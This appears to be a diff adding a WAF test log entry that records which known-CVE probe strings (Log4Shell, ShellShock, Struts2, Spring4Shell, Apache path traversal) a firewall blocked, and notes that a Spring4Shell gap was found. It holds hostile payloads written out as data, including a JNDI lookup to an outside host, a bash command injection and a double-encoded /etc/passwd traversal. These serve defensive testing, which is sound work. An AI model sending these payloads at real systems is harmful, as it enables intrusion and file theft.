@@ -1,0 +1,14 @@
+# WAF-023 — CVE signature coverage and virtual patching
+- Date/time: 2026-11-27 13:23 (+0545)
+- WAF profile mode used: MITIGATION (paranoia LOW)
+- Request(s) sent (inert markers, no vulnerable origin exploitation):
+  - Log4Shell CVE-2021-44228: `User-Agent: ${jndi:ldap://lab.invalid/a}` → **403 block** (RCE DROPS, rule 005031004 — verified in WAF-014)
+  - ShellShock CVE-2014-6271: `User-Agent: () { :; }; /bin/bash -c 'id'` → **403 block**
+  - Struts2 S2-045 CVE-2017-5638: `Content-Type: %{(#a=1)}` → **403 block**
+  - Spring4Shell CVE-2022-22965: `?q=class.module.classLoader.resources.context.parent.pipeline.first.pattern` → **200, passed** (no matching signature)
+  - Apache HTTPD 2.4.49 CVE-2021-41773: `?q=..%252f..%252f..%252fetc%252fpasswd` (double-encoded) → **403 block** (DIR TRAVERSAL rule 004001002)
+- WAF response: 403 for 4/5 CVEs; Spring4Shell marker passes
+- Incident: DROP events 13:23:37–44 for the blocked markers (e.g. `a3e0a3ae7fce674e547075a0650f5e10` DIR TRAVERSAL 004001002)
+- Expected vs actual: Expected: exploit attempts blocked with CVE/framework signature; record rule. Actual: 4/5 blocked; Spring4Shell marker intercepted-gap recorded
+- Status: PP
+- Notes: "Automated Patches" flow (v9 scan report) not verifiable in this console — no scan-report ingestion UI seen; documented as not-verified.
